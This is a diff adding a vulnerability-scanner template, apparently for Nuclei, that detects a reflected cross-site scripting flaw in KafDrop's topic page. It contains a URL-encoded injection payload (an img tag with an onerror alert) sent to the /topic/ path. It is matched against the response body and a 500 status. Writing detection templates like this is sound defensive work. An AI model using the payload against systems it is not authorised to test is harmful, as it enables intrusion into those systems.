@@ -1,0 +1,23 @@
+id: kafdrop-xss
+info:
+  name: KafDrop - Cross-Site Scripting
+  severity: high
+  tags:
+  - kafdrop
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/topic/e''%22%3E%3Cimg%20src=x%20onerror=alert(2)%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - Kafdrop
+    - <img src=x onerror=alert(2)>
+  - type: status
+    status:
+    - 500
